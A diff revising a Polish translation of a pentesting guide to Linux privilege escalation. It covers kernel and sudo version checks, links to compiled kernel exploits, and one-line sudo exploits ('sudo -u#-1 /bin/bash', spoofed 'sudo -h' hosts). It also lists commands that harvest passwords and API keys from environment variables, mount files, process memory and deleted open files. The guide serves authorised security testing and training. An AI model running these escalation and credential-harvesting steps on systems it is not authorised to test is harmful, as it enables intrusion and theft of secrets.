@@ -1,14 +1,14 @@
-# Eskalacja uprawnień w systemie Linux
+# <span class="translation-source-anchor" id="linux-privilege-escalation"></span>Eskalacja uprawnień w Linuksie
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Aby uzyskać szerszy kontekst i poznać historyczne procedury rekonesansu, zapoznaj się z zasobami g0tmi1k, Payatu, SANS, LPE Workshop, Linux-Privilege-Escalation i linux-private-i wymienionymi w sekcji z odnośnikami.<sup>[[5]](#references)[[6]](#references)[[7]](#references)[[10]](#references)[[11]](#references)[[13]](#references)</sup>
+Aby uzyskać szerszy kontekst i poznać historyczne metody enumeracji, porównaj zasoby g0tmi1k, Payatu, SANS, LPE Workshop, Linux-Privilege-Escalation i linux-private-i wymienione w źródłach.<sup>[[5]](#references)[[6]](#references)[[7]](#references)[[10]](#references)[[11]](#references)[[13]](#references)</sup>
 
-## Informacje o systemie
+## <span class="translation-source-anchor" id="system-information"></span>Informacje o systemie
 
-### Informacje o systemie operacyjnym
+### <span class="translation-source-anchor" id="os-info"></span>Informacje o systemie operacyjnym
 
-Zacznijmy od zdobycia pewnej wiedzy o uruchomionym systemie operacyjnym.
+Zacznijmy od poznania uruchomionego systemu operacyjnego
 
 ```bash
 (cat /proc/version || uname -a ) 2>/dev/null
@@ -18,25 +18,25 @@ cat /etc/os-release 2>/dev/null # universal on modern systems
 
 ### Ścieżka
 
-Jeśli **masz uprawnienia do zapisu w dowolnym katalogu znajdującym się w zmiennej `PATH`**, możesz przejąć niektóre biblioteki lub pliki binarne:
+Jeśli **masz uprawnienia do zapisu w dowolnym folderze znajdującym się w zmiennej `PATH`** , możesz przejąć kontrolę nad niektórymi bibliotekami lub plikami binarnymi:
 
 ```bash
 echo $PATH
 ```
 
-### Informacje o środowisku
+### <span class="translation-source-anchor" id="env-info"></span>Informacje o zmiennych środowiskowych
 
-Ciekawe informacje, hasła lub klucze API w zmiennych środowiskowych?
+Czy w zmiennych środowiskowych znajdują się interesujące informacje, hasła lub klucze API?
 
 ```bash
 (env || set) 2>/dev/null
 ```
 
-### Eksploity jądra
+### <span class="translation-source-anchor" id="kernel-exploits"></span>Luki w jądrze
 
-Sprawdź wersję jądra i ustal, czy istnieje exploit, którego można użyć do eskalacji uprawnień.
+Sprawdź wersję jądra i poszukaj dostępnych exploitów, które można wykorzystać do eskalacji uprawnień
 
-Sekcja [Kernel/LPE/CVE](../../main-system-information/kernel-lpe-cves/README.md) zawiera przypadki lokalnej eskalacji uprawnień oraz linki do bardziej szczegółowych opracowań dotyczących jądra Linux w sekcji Binary Exploitation. Przed przetestowaniem danego przypadku zweryfikuj, czy dotyczy on używanej kompilacji i konfiguracji.
+[Sekcja Kernel/LPE/CVE](../../main-system-information/kernel-lpe-cves/README.md) zawiera przypadki lokalnej eskalacji uprawnień i odnośniki do bardziej szczegółowych opracowań dotyczących jądra Linuksa w dziale Binary Exploitation. Przed przetestowaniem opisanego przypadku zweryfikuj, czy dotyczy on danej kompilacji i konfiguracji.
 
 ```bash
 cat /proc/version
@@ -44,24 +44,24 @@ uname -a
 searchsploit "Linux Kernel"
 ```
 
-Możesz znaleźć dobrą listę podatnych jąder oraz kilka już **skompilowanych exploitów** tutaj: [https://github.com/lucyoa/kernel-exploits](https://github.com/lucyoa/kernel-exploits) i [exploitdb sploits](https://gitlab.com/exploit-database/exploitdb-bin-sploits).<sup>[[12]](#references)</sup>\
-Inne strony, na których znajdziesz **skompilowane exploity**: [https://github.com/bwbwbwbw/linux-exploit-binaries](https://github.com/bwbwbw/linux-exploit-binaries), [https://github.com/Kabot/Unix-Privilege-Escalation-Exploits-Pack](https://github.com/Kabot/Unix-Privilege-Escalation-Exploits-Pack)
+Tutaj znajdziesz listę podatnych jąder oraz już **skompilowane exploity** : [https://github.com/lucyoa/kernel-exploits](https://github.com/lucyoa/kernel-exploits) oraz [exploity z Exploit-DB](https://gitlab.com/exploit-database/exploitdb-bin-sploits).<sup>[[12]](#references)</sup>\
+Inne strony, na których można znaleźć **skompilowane exploity**: [https://github.com/bwbwbwbw/linux-exploit-binaries](https://github.com/bwbwbwbw/linux-exploit-binaries), [https://github.com/Kabot/Unix-Privilege-Escalation-Exploits-Pack](https://github.com/Kabot/Unix-Privilege-Escalation-Exploits-Pack)
 
-Aby wyodrębnić wszystkie podatne wersje jądra z tej strony, możesz wykonać:
+Aby wyodrębnić z tej strony wszystkie podatne wersje jądra, możesz użyć:
 
 ```bash
 curl https://raw.githubusercontent.com/lucyoa/kernel-exploits/master/README.md 2>/dev/null | grep "Kernels: " | cut -d ":" -f 2 | cut -d "<" -f 1 | tr -d "," | tr ' ' '\n' | grep -v "^\d\.\d$" | sort -u -r | tr '\n' ' '
 ```
 
-Narzędzia, które mogą pomóc w wyszukiwaniu exploitów dla kernela:
+Narzędzia, które mogą pomóc w wyszukiwaniu exploitów na jądro:
 
 [linux-exploit-suggester.sh](https://github.com/mzet-/linux-exploit-suggester)\
 [linux-exploit-suggester2.pl](https://github.com/jondonas/linux-exploit-suggester-2)\
-[linuxprivchecker.py](http://www.securitysift.com/download/linuxprivchecker.py) (uruchom NA ofierze, sprawdza tylko exploity dla kernela 2.x)
+[linuxprivchecker.py](http://www.securitysift.com/download/linuxprivchecker.py) (uruchom w SYSTEMIE OFIARY; sprawdza exploity tylko dla jądra w wersji 2.x)
 
-Zawsze **wyszukaj wersję kernela w Google**. Być może Twoja wersja kernela jest wymieniona w jakimś exploicie, dzięki czemu będziesz mieć pewność, że ten exploit jest odpowiedni.
+Zawsze **wyszukaj wersję jądra w Google** — być może jest ona wymieniona w opisie exploita, co pozwoli upewnić się, że exploit zadziała.
 
-Dodatkowe techniki wykorzystania kernela:
+Dodatkowe techniki wykorzystujące luki w jądrze:
 
 {{#ref}}
 ../../../binary-exploitation/linux-kernel-exploitation/adreno-a7xx-sds-rb-priv-bypass-gpu-smmu-kernel-rw.md
@@ -72,7 +72,7 @@ Dodatkowe techniki wykorzystania kernela:
 
 ### CVE-2016-5195 (DirtyCow)
 
-Eskalacja uprawnień w Linuksie — Linux Kernel <= 3.19.0-73.8
+Eskalacja uprawnień w Linuksie — jądro Linuksa w wersji ≤ 3.19.0-73.8
 
 ```bash
 # make dirtycow stable
@@ -82,35 +82,35 @@ https://github.com/dirtycow/dirtycow.github.io/wiki/PoCs
 https://github.com/evait-security/ClickNRoot/blob/master/1/exploit.c
 ```
 
-### Wersja sudo
+### <span class="translation-source-anchor" id="sudo-version"></span>Wersja sudo
 
-Na podstawie podatnych wersji sudo, które pojawiają się w:
+Na podstawie podatnych wersji sudo wymienionych w:
 
 ```bash
 searchsploit sudo
 ```
 
-Możesz sprawdzić, czy wersja sudo jest podatna, za pomocą tego polecenia grep.
+Możesz sprawdzić, czy dana wersja sudo jest podatna na zagrożenia, używając tego polecenia grep.
 
 ```bash
 sudo -V | grep "Sudo ver" | grep "1\.[01234567]\.[0-9]\+\|1\.8\.1[0-9]\*\|1\.8\.2[01234567]"
 ```
 
-### Sudo < 1.9.17p1
+### sudo < 1.9.17p1
 
-W upstreamowym sudo **1.9.14–1.9.17** nieuprzywilejowani użytkownicy lokalni mogą uzyskać uprawnienia roota za pomocą opcji `--chroot`, gdy sudo ładuje `/etc/nsswitch.conf` z katalogu kontrolowanego przez użytkownika; upstream naprawił ten problem w wersji **1.9.17p1**. Sprawdź wszystkie pliki binarne sudo z ustawionym bitem setuid roota w odpowiednich ścieżkach, ponieważ `sudo -V` podaje informacje tylko o pliku binarnym wybranym przez `PATH`. Pakiety dystrybucji mogą zawierać poprawkę przeniesioną z nowszej wersji bez zmiany upstreamowego ciągu wersji, dlatego sprawdź też status pakietu dostawcy. Zobacz [advisory opiekuna sudo](https://www.openwall.com/lists/oss-security/2025/06/30/3).<sup>[[28]](#references)[[29]](#references)</sup>
+Upstreamowe wersje sudo **od 1.9.14 do 1.9.17** umożliwiają nieuprzywilejowanym użytkownikom lokalnym uzyskanie uprawnień roota za pomocą opcji `--chroot`, gdy sudo wczytuje plik `/etc/nsswitch.conf` z katalogu kontrolowanego przez użytkownika; poprawkę wprowadzono w upstreamowej wersji **1.9.17p1**. Sprawdź każdy plik wykonywalny sudo z ustawionym bitem setuid roota w odpowiednich ścieżkach, ponieważ `sudo -V` podaje wersję tylko pliku binarnego wybranego przez `PATH`. Pakiety dystrybucji mogą zawierać poprawkę przeniesioną z nowszej wersji bez zmiany numeru wersji upstream, dlatego sprawdź również status pakietu dostawcy. Zobacz [komunikat opiekuna sudo](https://www.openwall.com/lists/oss-security/2025/06/30/3).<sup>[[28]](#references)[[29]](#references)</sup>
 
-Oto [PoC](https://github.com/pr0v3rbs/CVE-2025-32463_chwoot) wykorzystujący tę [podatność](https://nvd.nist.gov/vuln/detail/CVE-2025-32463). Przed uruchomieniem exploita upewnij się, że Twoja wersja `sudo` jest podatna i obsługuje funkcję `chroot`.
+Oto [PoC](https://github.com/pr0v3rbs/CVE-2025-32463_chwoot) pozwalający wykorzystać tę [lukę w zabezpieczeniach](https://nvd.nist.gov/vuln/detail/CVE-2025-32463). Przed uruchomieniem exploita upewnij się, że Twoja wersja `sudo` jest podatna na zagrożenia i obsługuje funkcję `chroot`.  
 
-Więcej informacji znajdziesz w oryginalnym [advisory dotyczącym podatności](https://www.stratascale.com/resource/cve-2025-32463-sudo-chroot-elevation-of-privilege/).<sup>[[28]](#references)</sup>
+Więcej informacji znajdziesz w oryginalnym [komunikacie o luce w zabezpieczeniach](https://www.stratascale.com/resource/cve-2025-32463-sudo-chroot-elevation-of-privilege/).<sup>[[28]](#references)</sup>
 
-### Obejście reguł sudo opartych na hoście (CVE-2025-32462)
+### <span class="translation-source-anchor" id="sudo-host-based-rules-bypass-cve-2025-32462"></span>Obejście reguł sudo opartych na nazwie hosta (CVE-2025-32462)
 
-Upstreamowe sudo **1.8.8–1.9.17** może sprawdzać reguły sudoers oparte na hoście, używając **nazwy hosta podanej przez użytkownika** w `sudo -h <host>` zamiast **rzeczywistej nazwy hosta**; upstream naprawił ten problem w wersji **1.9.17p1**. Użytkownik nadal musi mieć pasujący wpis sudoers dla wybranego hosta. Sprawdź poprawki przeniesione przez dostawcę oraz alternatywne pliki binarne sudo, a także lokalną politykę. Zobacz [advisory opiekuna sudo](https://www.openwall.com/lists/oss-security/2025/06/30/2).<sup>[[29]](#references)</sup>
+Upstreamowe wersje sudo **od 1.8.8 do 1.9.17** mogą oceniać reguły sudoers oparte na nazwie hosta, używając **nazwy hosta podanej przez użytkownika** z `sudo -h <host>` zamiast **rzeczywistej nazwy hosta**; poprawkę wprowadzono w upstreamowej wersji **1.9.17p1**. Użytkownik nadal musi mieć pasujący wpis sudoers na wybranym hoście. Sprawdź poprawki przeniesione przez dostawcę, alternatywne pliki binarne sudo oraz lokalną politykę. Zobacz [komunikat opiekuna sudo](https://www.openwall.com/lists/oss-security/2025/06/30/2).<sup>[[29]](#references)</sup>
 
-Wymagania:
+Requirements:
 - Podatna wersja sudo
-- Reguły sudoers specyficzne dla hosta (host nie jest ani bieżącą nazwą hosta, ani `ALL`)
+- Reguły sudoers dotyczące konkretnych hostów (host nie jest bieżącą nazwą hosta ani `ALL`)
 
 Przykładowy wzorzec sudoers:
 
@@ -120,32 +120,32 @@ Host_Alias     PROD    = prodbox
 alice          SERVERS, !PROD = NOPASSWD:ALL
 ```
 
-Exploit przez spoofing dozwolonego hosta:
+Wykorzystaj lukę, podszywając się pod dozwolony host:
 
 ```bash
 sudo -h devbox id
 sudo -h devbox -i
 ```
 
-Jeśli rozwiązywanie wybranej nazwy zostanie zablokowane, sprawdź, jak ta nazwa jest rozwiązywana na hoście. Sama obecność nazwy w logu lub pliku konfiguracyjnym nie oznacza, że można ją rozwiązać, a zmiana `/etc/hosts` zwykle wymaga uprzywilejowanego dostępu do zapisu.
+Jeśli rozwiązywanie wybranej nazwy się zawiesza, sprawdź, jak ta nazwa jest rozwiązywana na hoście. Sam fakt, że nazwa pojawia się w dzienniku lub pliku konfiguracyjnym, nie oznacza, że można ją rozwiązać, a zmiana pliku `/etc/hosts` zwykle wymaga uprzywilejowanego dostępu do zapisu.
 
 #### sudo < v1.8.28
 
-Ten [upstreamowy bypass Runas UID](https://ubuntu.com/security/CVE-2019-14287) wymaga skutecznej reguły sudo, która zezwala na wykonanie polecenia jako dowolny użytkownik z wyjątkiem roota, na przykład `(ALL, !root) /bin/bash`. Wywołujący musi również mieć prawo do użycia tej reguły, w tym spełniać wszelkie wymagania uwierzytelniania. Sprawdź komunikat bezpieczeństwa dotyczący zainstalowanego pakietu: dostawcy przenosili poprawkę do wydań, których wyświetlana wersja upstream nadal jest niższa niż 1.8.28. Sama reguła `!root` lub stara wersja nie potwierdza podatności. Podczas pasywnej enumeracji nie testuj uprzywilejowanego polecenia.
+To [obejście ograniczenia UID w Runas w wersji upstream](https://ubuntu.com/security/CVE-2019-14287) wymaga aktywnej reguły sudo zezwalającej na uruchomienie polecenia jako użytkownik `ALL`, z wyjątkiem roota, na przykład `(ALL, !root) /bin/bash`. Wywołujący musi mieć również prawo do użycia tej reguły, w tym spełnić ewentualny wymóg uwierzytelnienia. Sprawdź komunikat dotyczący zainstalowanego pakietu: dostawcy przenieśli poprawkę do wydań, których wyświetlana wersja upstream nadal jest niższa niż 1.8.28. Sama reguła `!root` lub stara wersja nie potwierdza podatności. Nie testuj uprzywilejowanego polecenia podczas pasywnego rozpoznania.
 
 ```
 sudo -u#-1 /bin/bash
 ```
 
-### Weryfikacja podpisu dmesg nie powiodła się
+### <span class="translation-source-anchor" id="dmesg-signature-verification-failed"></span>Weryfikacja sygnatury dmesg nie powiodła się
 
-Sprawdź box smasher2 z HTB, aby zobaczyć **przykład** wykorzystania tej vuln.
+Sprawdź **maszynę smasher2 na HTB** , aby zobaczyć **przykład** wykorzystania tej luki
 
 ```bash
 dmesg 2>/dev/null | grep "signature"
 ```
 
-### Więcej enumeracji systemu
+### <span class="translation-source-anchor" id="more-system-enumeration"></span>Dalsza enumeracja systemu
 
 ```bash
 date 2>/dev/null #Date
@@ -154,7 +154,7 @@ lscpu #CPU info
 lpstat -a 2>/dev/null #Printers info
 ```
 
-## Wylicz możliwe zabezpieczenia
+## <span class="translation-source-anchor" id="enumerate-possible-defenses"></span>Sprawdź możliwe zabezpieczenia
 
 ### AppArmor
 
@@ -188,7 +188,7 @@ fi
 (grep "exec-shield" /etc/sysctl.conf || echo "Not found Execshield")
 ```
 
-### SElinux
+### SELinux
 
 ```bash
  (sestatus 2>/dev/null || echo "Not found sestatus")
@@ -201,18 +201,18 @@ cat /proc/sys/kernel/randomize_va_space 2>/dev/null
 #If 0, not enabled
 ```
 
-## Container Breakout
+## <span class="translation-source-anchor" id="container-breakout"></span>Ucieczka z kontenera
 
-Jeśli znajdujesz się wewnątrz kontenera, zacznij od poniższej sekcji dotyczącej bezpieczeństwa kontenerów, a następnie przejdź do stron poświęconych nadużyciom specyficznym dla danego środowiska uruchomieniowego:
+Jeśli jesteś wewnątrz kontenera, zacznij od poniższej sekcji dotyczącej bezpieczeństwa kontenerów, a następnie przejdź do stron opisujących nadużycia specyficzne dla danego środowiska uruchomieniowego:
 
 
 {{#ref}}
 ../../containers-namespaces/container-security/
 {{#endref}}
 
-## Dyski
+## <span class="translation-source-anchor" id="drives"></span>Dyski
 
-Sprawdź, **co jest zamontowane, a co nie**, gdzie i dlaczego. Jeśli coś nie jest zamontowane, możesz spróbować to zamontować i sprawdzić, czy nie zawiera prywatnych informacji.
+Sprawdź **co jest zamontowane, a co odmontowane**, gdzie i dlaczego. Jeśli coś jest odmontowane, możesz spróbować to zamontować i poszukać prywatnych informacji
 
 ```bash
 ls /dev 2>/dev/null | grep -i "sd"
@@ -221,37 +221,37 @@ cat /etc/fstab 2>/dev/null | grep -v "^#" | grep -Pv "\W*\#" 2>/dev/null
 grep -E "(user|username|login|pass|password|pw|credentials)[=:]" /etc/fstab /etc/mtab 2>/dev/null
 ```
 
-## Przydatne oprogramowanie
+## <span class="translation-source-anchor" id="useful-software"></span>Przydatne oprogramowanie
 
-Wylistuj przydatne pliki binarne
+Sprawdź dostępne przydatne pliki binarne
 
 ```bash
 which nmap aws nc ncat netcat nc.traditional wget curl ping gcc g++ make gdb base64 socat python python2 python3 python2.7 python2.6 python3.6 python3.7 perl php ruby xterm doas sudo fetch docker lxc ctr runc rkt kubectl 2>/dev/null
 ```
 
-Sprawdź też, czy zainstalowany jest **jakikolwiek kompilator**. Przyda się to, jeśli musisz użyć jakiegoś kernel exploita, ponieważ zaleca się skompilować go na maszynie, na której zamierzasz go użyć (lub na podobnej).
+Sprawdź też, czy **zainstalowano jakiś kompilator**. Może się przydać, jeśli musisz użyć exploita na jądro, ponieważ zaleca się skompilowanie go na maszynie, na której zamierzasz go użyć (lub podobnej)
 
 ```bash
 (dpkg --list 2>/dev/null | grep "compiler" | grep -v "decompiler\|lib" 2>/dev/null || yum list installed 'gcc*' 2>/dev/null | grep gcc 2>/dev/null; which gcc g++ 2>/dev/null || locate -r "/gcc[0-9\.-]\+$" 2>/dev/null | grep -v "/doc/")
 ```
 
-### Zainstalowane podatne oprogramowanie
+### <span class="translation-source-anchor" id="vulnerable-software-installed"></span>Zainstalowane podatne oprogramowanie
 
-Sprawdź **wersje zainstalowanych pakietów i usług**. Być może zainstalowano starą wersję Nagiosa, którą można wykorzystać do eskalacji uprawnień…\
-Zaleca się ręczne sprawdzenie wersji bardziej podejrzanego zainstalowanego oprogramowania.
+Sprawdź **wersje zainstalowanych pakietów i usług**. Być może zainstalowano starą wersję Nagiosa (na przykład), którą można wykorzystać do eskalacji uprawnień…\
+Zaleca się ręczne sprawdzenie wersji najbardziej podejrzanego zainstalowanego oprogramowania.
 
 ```bash
 dpkg -l #Debian
 rpm -qa #Centos
 ```
 
-Jeśli masz dostęp SSH do maszyny, możesz również użyć **openVAS**, aby sprawdzić, czy na maszynie nie są zainstalowane nieaktualne i podatne na ataki programy.
+Jeśli masz dostęp SSH do maszyny, możesz również użyć **OpenVAS** , aby sprawdzić, czy zainstalowane na niej oprogramowanie jest przestarzałe i podatne na ataki.
 
-> [!NOTE] > _Pamiętaj, że te polecenia wyświetlą dużo informacji, które w większości będą bezużyteczne, dlatego zaleca się użycie aplikacji takich jak OpenVAS lub podobnych, które sprawdzą, czy którakolwiek z zainstalowanych wersji oprogramowania jest podatna na znane exploity_
+> [!NOTE] > _Pamiętaj, że te polecenia wyświetlą mnóstwo informacji, z których większość będzie bezużyteczna. Dlatego zaleca się użycie aplikacji takich jak OpenVAS lub podobnych, które sprawdzą, czy wersje zainstalowanego oprogramowania są podatne na znane exploity_
 
-## Procesy
+## <span class="translation-source-anchor" id="processes"></span>Procesy
 
-Sprawdź, **jakie procesy** są uruchomione, i zweryfikuj, czy któryś z nich ma **większe uprawnienia, niż powinien** (może Tomcat uruchomiony jako root?)
+Sprawdź, **jakie procesy** są uruchomione i czy któryś z nich ma **większe uprawnienia, niż powinien** (może Tomcat jest uruchomiony jako root?)
 
 ```bash
 ps aux
@@ -259,12 +259,12 @@ ps -ef
 top -n 1
 ```
 
-Zawsze sprawdzaj, czy nie działają [**debuggery electron/cef/chromium** — możesz je wykorzystać do eskalacji uprawnień](../../software-information/electron-cef-chromium-debugger-abuse.md). **Linpeas** wykrywa je, sprawdzając parametr `--inspect` w wierszu poleceń procesu.\
-Sprawdź też, **jakie masz uprawnienia do plików binarnych procesów** — może uda Ci się nadpisać któryś z nich.
+Zawsze sprawdzaj, czy nie działają [**debuggery Electron/CEF/Chromium** — możesz je wykorzystać do eskalacji uprawnień](../../software-information/electron-cef-chromium-debugger-abuse.md). **Linpeas** wykrywa je, sprawdzając parametr `--inspect` w wierszu poleceń procesu.\
+Sprawdź też **swoje uprawnienia do plików binarnych procesów** — może uda ci się coś nadpisać.
 
-### Łańcuchy procesów nadrzędnych i potomnych między użytkownikami
+### <span class="translation-source-anchor" id="cross-user-parent-child-chains"></span>Łańcuchy procesów nadrzędnych i potomnych między użytkownikami
 
-Proces potomny działający jako **inny użytkownik** niż jego proces nadrzędny nie jest automatycznie złośliwy, ale stanowi przydatny **sygnał do wstępnej analizy**. Niektóre przejścia są spodziewane (`root` uruchamiający usługę jako inny użytkownik, menedżery logowania tworzące procesy sesji), ale nietypowe łańcuchy mogą ujawniać wrappery, narzędzia debugujące, mechanizmy persistence lub słabe granice zaufania środowiska uruchomieniowego.
+Proces potomny działający jako **inny użytkownik** niż jego proces nadrzędny nie jest automatycznie złośliwy, ale stanowi użyteczny **sygnał do wstępnej analizy**. Niektóre zmiany są spodziewane (`root` uruchamiający usługę jako użytkownik usługi, menedżery logowania tworzące procesy sesji), ale nietypowe łańcuchy mogą ujawnić opakowujące skrypty, narzędzia pomocnicze do debugowania, mechanizmy utrwalania dostępu lub słabe granice zaufania w środowisku uruchomieniowym.
 
 Szybki przegląd:
 
@@ -273,13 +273,13 @@ ps -eo pid,ppid,user,comm,args --sort=ppid
 pstree -alp
 ```
 
-Jeśli znajdziesz zaskakujący łańcuch, sprawdź wiersz poleceń procesu nadrzędnego oraz wszystkie pliki wpływające na jego działanie (`config`, `EnvironmentFile`, skrypty pomocnicze, katalog roboczy i zapisywalne argumenty). W kilku rzeczywistych ścieżkach privesc sam proces potomny nie był zapisywalny, ale **konfiguracja kontrolowana przez proces nadrzędny** lub łańcuch skryptów pomocniczych już tak.
+Jeśli znajdziesz zaskakujący łańcuch, sprawdź wiersz poleceń procesu nadrzędnego oraz wszystkie pliki wpływające na jego działanie (`config`, `EnvironmentFile`, skrypty pomocnicze, katalog roboczy, zapisywalne argumenty). W kilku rzeczywistych przypadkach eskalacji uprawnień sam proces potomny nie był zapisywalny, ale zapisywalna **konfiguracja kontrolowana przez proces nadrzędny** lub łańcuch skryptów pomocniczych już tak.
 
-### Usunięte pliki wykonywalne i otwarte pliki oznaczone jako usunięte
+### <span class="translation-source-anchor" id="deleted-executables-and-deleted-open-files"></span>Usunięte pliki wykonywalne i otwarte pliki usunięte z systemu
 
-Artefakty środowiska uruchomieniowego często pozostają dostępne **po usunięciu**. Przydaje się to zarówno do eskalacji uprawnień, jak i odzyskiwania dowodów z procesu, który nadal ma otwarte poufne pliki.
+Artefakty środowiska uruchomieniowego często pozostają dostępne **po usunięciu**. Jest to przydatne zarówno przy eskalacji uprawnień, jak i odzyskiwaniu dowodów z procesu, który nadal ma otwarte poufne pliki.
 
-Sprawdź, czy istnieją usunięte pliki wykonywalne:
+Sprawdź, czy nie ma usuniętych plików wykonywalnych:
 
 ```bash
 pid=<PID>
@@ -288,56 +288,56 @@ readlink /proc/$pid/exe
 tr '\0' ' ' </proc/$pid/cmdline; echo
 ```
 
-Jeśli `/proc/<PID>/exe` wskazuje na `(deleted)`, proces nadal uruchamia stary obraz binarny z pamięci. To mocny sygnał, który warto zbadać, ponieważ:
+Jeśli `/proc/<PID>/exe` wskazuje na `(deleted)`, proces nadal uruchamia stary obraz pliku binarnego znajdujący się w pamięci. To mocny sygnał, by przeprowadzić analizę, ponieważ:
 
 - usunięty plik wykonywalny może zawierać interesujące ciągi znaków lub dane uwierzytelniające
 - działający proces może nadal udostępniać przydatne deskryptory plików
-- usunięty plik binarny z podwyższonymi uprawnieniami może wskazywać na niedawną manipulację lub próbę zatarcia śladów
+- usunięty uprzywilejowany plik binarny może wskazywać na niedawne manipulacje lub próbę zatarcia śladów
 
-Zbierz globalnie pliki, które są otwarte, ale usunięte:
+Zbierz informacje o otwartych plikach usuniętych z systemu dla wszystkich procesów:
 
 ```bash
 lsof +L1
 ```
 
-Jeśli znajdziesz interesujący deskryptor, odzyskaj go bezpośrednio:
+Jeśli znajdziesz interesujący deskryptor, odzyskaj plik bezpośrednio:
 
 ```bash
 ls -l /proc/<PID>/fd
 cat /proc/<PID>/fd/<FD>
 ```
 
-Jest to szczególnie przydatne, gdy proces nadal ma otwarty usunięty sekret, skrypt, eksport bazy danych lub plik z flagą.
+Jest to szczególnie przydatne, gdy proces nadal ma otwarty usunięty plik z danymi poufnymi, skrypt, eksport bazy danych lub plik z flagą.
 
-### Monitorowanie procesów
+### <span class="translation-source-anchor" id="process-monitoring"></span>Monitorowanie procesów
 
-Do monitorowania procesów możesz użyć narzędzi takich jak [**pspy**](https://github.com/DominicBreuker/pspy). Może to być bardzo przydatne przy identyfikowaniu podatnych procesów, które są uruchamiane często lub po spełnieniu określonego zestawu warunków.
+Do monitorowania procesów możesz użyć narzędzi takich jak [**pspy**](https://github.com/DominicBreuker/pspy). Mogą one być bardzo przydatne do wykrywania podatnych procesów uruchamianych często lub po spełnieniu określonych warunków.
 
-#### Linux ProcMon z sudo
+#### <span class="translation-source-anchor" id="linux-procmon-under-sudo"></span>ProcMon w systemie Linux uruchomiony przez sudo
 
-[ProcMon for Linux](https://github.com/microsoft/ProcMon-for-Linux) może śledzić wybrane procesy i wywołania systemowe oraz zapisywać ślad w formacie SQLite. Jeśli `sudo -l` zezwala na nieograniczone uruchamianie polecenia `procmon` z uprawnieniami roota, rozważ, czy mogłoby ono monitorować wejście lub wyjście procesu innego użytkownika. To uprawnienie jest jedynie wskazówką do dalszej weryfikacji: znaczenie mają obsługa mechanizmu śledzenia, obowiązująca polityka oraz aktywność odpowiedniego procesu. Pliki śladów mogą zawierać sekrety, dlatego dokładnie analizuj wyeksportowane dane, do których masz uprawniony dostęp, i unikaj zbierania informacji o niezwiązanych procesach.
+[ProcMon dla systemu Linux](https://github.com/microsoft/ProcMon-for-Linux) może śledzić wybrane procesy i wywołania systemowe oraz zapisywać ślad w bazie SQLite. Jeśli `sudo -l` zezwala na uruchamianie polecenia `procmon` z nieograniczonymi uprawnieniami roota, rozważ, czy mogłoby ono przechwytywać dane wejściowe lub wyjściowe procesu innego użytkownika. To uprawnienie jest jedynie wskazówką do dalszej analizy: znaczenie mają obsługa śledzenia, obowiązująca polityka oraz aktywność odpowiedniego procesu. Pliki śladów mogą zawierać dane poufne, dlatego dokładnie sprawdzaj autoryzowane eksporty i unikaj zbierania danych o niepowiązanych procesach.
 
-### Pamięć procesów
+### <span class="translation-source-anchor" id="process-memory"></span>Pamięć procesu
 
-Niektóre usługi serwera zapisują **poświadczenia w postaci jawnego tekstu w pamięci**.\
-Zwykle do odczytu pamięci procesów należących do innych użytkowników potrzebne są **uprawnienia roota**, dlatego jest to zazwyczaj przydatniejsze, gdy masz już roota i chcesz znaleźć więcej poświadczeń.\
-Pamiętaj jednak, że **jako zwykły użytkownik możesz odczytywać pamięć procesów, których jesteś właścicielem**.
+Niektóre usługi serwera zapisują **dane uwierzytelniające w pamięci w postaci jawnego tekstu**.\
+Zazwyczaj do odczytania pamięci procesów należących do innych użytkowników potrzebne są **uprawnienia roota** , dlatego jest to zwykle bardziej przydatne, gdy masz już uprawnienia roota i chcesz znaleźć więcej danych uwierzytelniających.\
+Pamiętaj jednak, że **jako zwykły użytkownik możesz odczytywać pamięć procesów, które należą do ciebie**.
 
 > [!WARNING]
-> Pamiętaj, że obecnie większość maszyn **domyślnie nie zezwala na ptrace**, co oznacza, że nie możesz zrzucać pamięci innych procesów należących do nieuprzywilejowanego użytkownika.
+> Pamiętaj, że obecnie większość maszyn **domyślnie nie zezwala na ptrace** , co oznacza, że nie możesz zrzucać pamięci innych procesów należących do twojego nieuprzywilejowanego użytkownika.
 >
-> Dostępność ptrace kontroluje plik _**/proc/sys/kernel/yama/ptrace_scope**_:
+> Plik _**/proc/sys/kernel/yama/ptrace_scope**_ kontroluje dostępność ptrace:
 >
-> - **kernel.yama.ptrace_scope = 0**: wszystkie procesy mogą być debugowane, o ile mają ten sam UID. Tak działał ptrace w klasycznym modelu.
-> - **kernel.yama.ptrace_scope = 1**: debugować można tylko proces nadrzędny.
-> - **kernel.yama.ptrace_scope = 2**: tylko administrator może używać ptrace, ponieważ wymaga to uprawnienia CAP_SYS_PTRACE.
-> - **kernel.yama.ptrace_scope = 3**: żaden proces nie może być śledzony za pomocą ptrace. Po ustawieniu tej wartości do ponownego włączenia ptrace wymagany jest restart.
+> - **kernel.yama.ptrace_scope = 0**: można debugować wszystkie procesy, o ile mają ten sam UID. Tak właśnie klasycznie działało ptrace.
+> - **kernel.yama.ptrace_scope = 1**: można debugować tylko proces nadrzędny.
+> - **kernel.yama.ptrace_scope = 2**: z ptrace może korzystać tylko administrator, ponieważ wymagane są uprawnienia CAP_SYS_PTRACE.
+> - **kernel.yama.ptrace_scope = 3**: nie można śledzić żadnych procesów za pomocą ptrace. Po ustawieniu tej wartości ponowne uruchomienie systemu jest konieczne, aby znów włączyć ptrace.
 
-Proces działający z tym samym UID, który na krótko odblokowuje sejf haseł, może stanowić odrębną granicę bezpieczeństwa poświadczeń. Gdy śledzenie jest dozwolone, aktywny proces, którego pamięć można zrzucić, może ujawnić hasło do sejfu w wywołaniach systemowych odczytujących wejście lub w pamięci, mimo że sam zaszyfrowany plik sejfu pozostaje chroniony. `ptrace_scope=0` jest tylko jednym z wymaganych warunków: znaczenie mają również zgodność poświadczeń, możliwość zrzucenia pamięci procesu docelowego, inne moduły bezpieczeństwa Linuksa oraz czas działania procesu. To, że wpis z sejfu zawiera dane logowania roota Uniksa, wymaga osobnej weryfikacji możliwości ponownego użycia poświadczeń. Rutynowa enumeracja powinna wskazywać politykę oraz potencjalny proces lub ścieżki do sejfów, a nie przechwytywać wejście ani wyświetlać sekretów. Zobacz [dokumentację Yama w jądrze](https://cdn.kernel.org/doc/html/latest/admin-guide/LSM/Yama.html) oraz [kontrole dostępu ptrace](https://man7.org/linux/man-pages/man2/ptrace.2.html).
